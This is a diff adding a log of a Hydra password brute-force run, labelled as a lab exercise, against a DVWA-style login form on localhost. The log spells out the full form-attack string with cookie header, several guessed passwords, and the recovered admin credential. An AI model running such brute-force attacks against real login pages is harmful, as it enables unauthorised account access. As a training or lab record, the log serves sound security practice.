@@ -1,0 +1,19 @@
+[lab] Alvo: 127.0.0.1 | nível: high | lista: wordlists/passwords.txt (150 entradas)
+Hydra v9.6 (c) 2023 by van Hauser/THC & David Maciejak - Please do not use in military or secret service organizations, or for illegal purposes (this is non-binding, these *** ignore laws and ethics anyway).
+
+Hydra (https://github.com/vanhauser-thc/thc-hydra) starting at 2026-12-26 18:13:05
+[INFORMATION] escape sequence \: detected in module option, no parameter verification is performed.
+[DATA] max 4 tasks per 1 server, overall 4 tasks, 150 login tries (l:1/p:150), ~38 tries per task
+[DATA] attacking http-get-form://127.0.0.1:80/vulnerabilities/brute/:username=^USER^&password=^PASS^&Login=Login:H=Cookie\: PHPSESSID=<anonimizado>; security=high:F=Username and/or password incorrect.
+[ATTEMPT] target 127.0.0.1 - login "admin" - pass "123456" - 1 of 150 [child 0] (0/0)
+[ATTEMPT] target 127.0.0.1 - login "admin" - pass "123456789" - 2 of 150 [child 1] (0/0)
+[ATTEMPT] target 127.0.0.1 - login "admin" - pass "qwerty" - 3 of 150 [child 2] (0/0)
+[ATTEMPT] target 127.0.0.1 - login "admin" - pass "12345678" - 4 of 150 [child 3] (0/0)
+[80][http-get-form] host: 127.0.0.1   misc: /vulnerabilities/brute/:username=^USER^&password=^PASS^&Login=Login:H=Cookie\: PHPSESSID=<anonimizado>; security=high:F=Username and/or password incorrect.   login: admin   password: qwerty
+[STATUS] attack finished for 127.0.0.1 (valid pair found)
+1 of 1 target successfully completed, 1 valid password found
+Hydra (https://github.com/vanhauser-thc/thc-hydra) finished at 2026-12-26 18:13:05
+
+real	0m0.567s
+user	0m0.016s
+sys	0m0.028s
